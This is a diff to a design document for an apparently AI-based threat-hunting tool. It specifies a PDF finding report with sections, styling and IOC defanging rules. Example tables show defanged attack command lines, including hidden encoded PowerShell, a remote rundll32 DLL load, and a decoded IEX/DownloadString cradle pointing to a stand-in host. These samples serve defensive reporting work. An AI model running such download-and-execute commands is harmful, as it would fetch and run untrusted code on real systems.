@@ -149,7 +149,7 @@ This is the §18 hunting loop from the handbook, automated — with the coverage
 | **Coverage frontier** | ATT&CK (and asset) coverage accounting; a hunt "completes" only at 0 uncovered cells or an analyst waiver |
 | **Detection writer** | Converts a confirmed hunt into a draft **Sigma** rule (or Cortex BIOC / KQL) for review |
 | **Governance gates** | Read-only enforcement, PII redaction, query budgets, approval gate for state-changing actions, full audit trail |
-| **Report writer** | Analyst- and exec-facing write-ups; reusable hunt packages (hypothesis + query + baseline + triage) |
+| **Report writer** | Analyst- and exec-facing write-ups; reusable hunt packages (hypothesis + query + baseline + triage). Renders each finding as a polished **PDF report** — tables, embedded charts/evidence images, UTC timestamps, and **masked/defanged IOCs** (see §11) |
 
 ---
 
@@ -235,7 +235,86 @@ UI (later)     : a simple web panel for hunts, findings, coverage, approvals
 
 ---
 
-## 11. Build it in phases (start narrow)
+## 11. Output artifact — the Finding Report (PDF)
+
+Every confirmed (or escalated) finding is rendered as a **self-contained PDF** so it can be attached to a ticket, emailed to a customer, or filed as evidence. The report generator takes the finding's investigation-graph node + bound evidence and produces a consistent, auditable document.
+
+### What every report contains
+```
+1.  Header        title · finding ID · severity · confidence · status · report time (UTC)
+2.  Exec summary  2–3 plain-English sentences: what, where, why it matters
+3.  Timeline      a TABLE of key events, all timestamps in UTC (ISO-8601)
+4.  Evidence      the exact raw events behind the finding (a cited table) + a chart/
+                  process-tree image; "verified = cited, not asserted"
+5.  Analysis      what happened, mapped to MITRE ATT&CK (tactic + technique ID)
+6.  Command lines a TABLE of the suspicious/malicious command lines observed —
+                  MASKED/DEFANGED — with why-flagged (LOLBin, encoding, parent) + ATT&CK
+7.  Payload decode (conditional — only when encoded/obfuscated payloads are found) the
+                  encoded blob and its DECODED result, with the decode steps; see below
+8.  IOCs          a TABLE of indicators — ALL MASKED/DEFANGED (see rules below)
+9.  Scope/impact  affected hosts/identities (sensitive names partially masked)
+10. Recommend.    containment steps + a drafted detection (Sigma/BIOC)
+11. Appendix      the exact query used · data sources · coverage note · hunt ID
+```
+
+### Design rules
+- **Timestamps:** always **UTC, ISO-8601** (`2026-12-13T04:12:07Z`), with the source's local offset noted once. A relative column ("+0s, +18s…") helps readers follow the sequence.
+- **Tables over prose** for timelines, IOCs, and affected assets — scannable and consistent.
+- **Images / graphs:** embed, as vector (SVG→PDF), whichever fit the finding:
+  - a **beaconing / periodicity timeline** — each C2 check-in plotted on a time axis with the measured interval + jitter and request-size consistency (shows *activity over intervals*, not just a count);
+  - an **attack-path diagram** that "connects the dots" across **Internet → Perimeter → Endpoint → Internal** zones, with nodes (attacker/C2, gateway, host, servers) linked by labeled arrows;
+  - a **MITRE ATT&CK mapping** — a tactic heat-strip (which tactics were observed) plus a technique table (tactic · technique ID · name · evidence);
+  - process-tree / logon-graph snippets where relevant. Keep all legible in grayscale.
+- **No raw secrets/PII:** internal usernames, tokens, and emails are **partially masked**; full values live only in the evidence store, accessible to authorized analysts.
+
+### Report styling / branding (house style)
+The report must look like a **formal, professional vendor report — clean and light, not a dark "glossy" theme.** Fixed house style:
+- **Light layout:** white page background; the only solid-color block is a slim **navy header band** (`#143b66 → #0f2f53`) carrying the **Vigil-X logo** and bold **VIGIL-X** wordmark (with the `-X` in accent blue `#54b4f0`) plus a right-aligned document-control block (Report ID · Generated (UTC) · Version).
+- **Blue as accent, never a flood:** soft blue section-header bars (`#eaf2fb` with a `#2b82d4` left rule), white KPI cards with a thin blue top border, navy table headers (`#143b66`, white text) with light zebra striping (`#f5f8fc`).
+- **Structure, in order:** header band → classification strip ("Confidential — Internal Use Only") → title → **KPI strip** (Severity · Confidence · Primary ATT&CK · Status · First seen) → key-facts table → numbered sections → footer with document-control line.
+- **Figures:** on light cards with pastel zone fills and white nodes (not dark); every figure gets a **"Figure N — …" caption** that cross-references the relevant section.
+- **Typography:** clean sans (Segoe UI/Calibri), navy headings, generous whitespace; monospace only for IOCs, queries, hashes and IDs.
+- Set `print-color-adjust: exact` so accent fills render in the PDF. Keep the palette and spacing consistent across every report so outputs are instantly recognizable as Vigil-X.
+- **Command-lines section (§6):** a five-column table — `Time (UTC) · Process · Command line (masked) · Why flagged · ATT&CK` — with the command text in monospace and a short amber "defanged/masked" note above it.
+- **Payload-decoding section (§7):** a **two-pane side-by-side layout** — an **amber-headed "Encoded input (truncated)"** pane (`#8a5a12` header) next to a **green-headed "Decoded output (defanged)"** pane (`#2e8b57` header), both monospace on a light panel — followed by a **"Decode steps"** line and a **"Yields"** line (revealed URL/TTP). Amber = raw/untrusted artifact, green = safe decoded result. This section renders only when an encoded payload exists.
+- **Cross-references:** sections cite each other by number (e.g. the timeline and IOC rows point to "§7 decode"), so a reader can follow the loader → decoded cradle → C2 chain.
+
+### IOC masking / defang convention (built in)
+Reports are safe to share by default — indicators are **defanged** so they can't be clicked/executed, and sensitive values are **partially redacted**:
+```
+Domain   evil-c2.example.com      →  evil-c2[.]example[.]com
+URL      http://x.com/gate.php    →  hxxp://x[.]com/gate[.]php
+IPv4     185.220.101.45           →  185.220.xxx.xxx   (or 185[.]220[.]101[.]45 if full needed)
+Email    bob.admin@corp.com       →  b******n@corp.com
+Hash     <sha256>                 →  first 12 + last 4 chars (full in evidence store)
+User     svc_sql_prod             →  svc_sql_****
+Host     FIN-DC01                 →  FIN-DC01  (role shown; rename only if externally shared)
+```
+A single policy flag controls strictness: **internal** reports may show full IOCs; **external/customer** reports force full masking + defang. The masker runs on the *rendered* report, never storing unmasked values in the shareable file.
+
+### Suspicious command lines (always, when present)
+When the finding involves process execution, the report includes a **Command Lines** table listing each flagged command — **defanged and with sensitive paths/args masked** — alongside *why it was flagged* and its ATT&CK technique:
+```
+Process        Command line (masked/defanged)                  Why flagged           ATT&CK
+powershell.exe powershell -nop -w hidden -enc SQBFAFgA…        encoded + hidden win   T1059.001
+rundll32.exe   rundll32 hxxp://x[.]app/a,Start                 remote DLL, no args    T1218.011
+cmd.exe        cmd /c copy \\FIN-WKS-2207\C$\…                 admin-share copy       T1021.002
+```
+Full argument strings (with real paths/hosts) remain only in the evidence store.
+
+### Payload decoding / deobfuscation (conditional)
+When an **encoded or obfuscated payload** is found (Base64, PowerShell `-enc`, gzip+Base64, char-code arrays, XOR, etc.), the report adds a **Decoding** section that shows, side by side, the **encoded input** (truncated + defanged) and the **decoded output** (defanged), plus the **decode steps** taken:
+```
+Encoded : powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA… (Base64 / UTF-16LE)
+Steps   : 1) Base64-decode  2) UTF-16LE text  3) extract download cradle
+Decoded : IEX (New-Object Net.WebClient).DownloadString('hxxps://cdn-sync[.]app/v1/s')
+Yields  : stage-2 URL (new IOC) + TTP = fileless download cradle (T1059.001 / T1105)
+```
+Rules: any URL/host/IP revealed by decoding is **defanged** before display; decoding is performed on stored evidence in a safe context (never executed); the full decoded artifact is kept in the evidence store, and the report shows the relevant excerpt. This section is **omitted entirely** when no encoded payload is present.
+
+---
+
+## 12. Build it in phases (start narrow)
 
 | Phase | Scope | Deliverable |
 |-------|-------|-------------|
@@ -249,7 +328,7 @@ UI (later)     : a simple web panel for hunts, findings, coverage, approvals
 
 ---
 
-## 12. The hard parts (plan for these)
+## 13. The hard parts (plan for these)
 
 ```
 • Hallucinated findings  → evidence-binding + verbatim-cite rule (principle #2)
@@ -264,7 +343,7 @@ UI (later)     : a simple web panel for hunts, findings, coverage, approvals
 
 ---
 
-## 13. Why this is worth building
+## 14. Why this is worth building
 
 - It's the **defensive counterpart** to the autonomous-offense trend — and that category (AI SOC analyst / autonomous hunter) is where the industry is heading.
 - It's a standout **portfolio project** for a threat-hunting / detection-engineering career — it demonstrates hunting methodology, detection engineering, data engineering, and responsible AI use in one artifact (ties directly to handbook project ideas #9 and #12).
